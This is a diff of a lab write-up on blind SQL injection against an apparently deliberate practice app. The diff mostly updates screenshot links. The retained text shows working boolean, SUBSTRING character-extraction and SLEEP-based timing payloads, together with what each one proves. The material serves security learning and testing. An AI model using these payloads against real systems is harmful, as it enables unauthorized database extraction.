@@ -22,14 +22,14 @@ Blind boolean injection relies on asking the database a True/False question and 
 ```
 **Result:** Page rendered product #2 normally. (**TRUE** condition)
 
-![Boolean TRUE condition — product rendering normally](../evidence/02-vulnshop-blind/boolean-true.png)
+![Boolean TRUE condition — product rendering normally](../evidence/02-vulnshop-blind-techniques/01-boolean-true.png)
 
 ```sql
 ?id=2 AND 1=2
 ```
 **Result:** Page returned an empty state / "Product not found". (**FALSE** condition)
 
-![Boolean FALSE condition — empty state returned](../evidence/02-vulnshop-blind/boolean-false.png)
+![Boolean FALSE condition — empty state returned](../evidence/02-vulnshop-blind-techniques/02-boolean-false.png)
 
 **What this proves:** The database evaluates the appended logic. Because TRUE matches the baseline and FALSE breaks it, this gives a reliable oracle for extracting data one character at a time.
 
@@ -42,10 +42,14 @@ With a working boolean oracle, data extraction is possible by asking about speci
 ```
 **Result:** Page rendered normally (**TRUE** — first letter is `v`)
 
+![SUBSTRING TRUE — confirming the first letter is 'v'](../evidence/02-vulnshop-blind-techniques/03-substring-true-v.png)
+
 ```sql
 ?id=2 AND SUBSTRING(database(),1,1)='x'
 ```
 **Result:** Empty state returned (**FALSE** — first letter is not `x`)
+
+![SUBSTRING FALSE — confirming the first letter is not 'x'](../evidence/02-vulnshop-blind-techniques/04-substring-false-x.png)
 
 **What this proves:** Though slow manually, this process can be automated to binary-search every character of every table and column — extracting the entire database without ever seeing a SQL error or a reflected data field.
 
@@ -58,12 +62,14 @@ Time-based injection is the fallback for when an application returns the identic
 ```
 **Result:** Request hung for ~5 seconds before the page loaded.
 
-![Time-based delay — ~5 second response time confirming conditional SLEEP](../evidence/02-vulnshop-blind/time-delay.png)
+![Time-based TRUE — ~5 second response time confirming conditional SLEEP](../evidence/02-vulnshop-blind-techniques/05-timebased-true-sleep.png)
 
 ```sql
 ?id=2 AND IF(1=2, SLEEP(5), 0)
 ```
 **Result:** Page loaded instantly (baseline time).
+
+![Time-based FALSE — instant response, baseline comparison](../evidence/02-vulnshop-blind-techniques/06-timebased-false-baseline.png)
 
 **What this proves:** The database executes `SLEEP()` conditionally — response time becomes the exfiltration channel. Heavily used in real-world engagements against fully blind targets, though noisier and slower than boolean-based extraction.
 
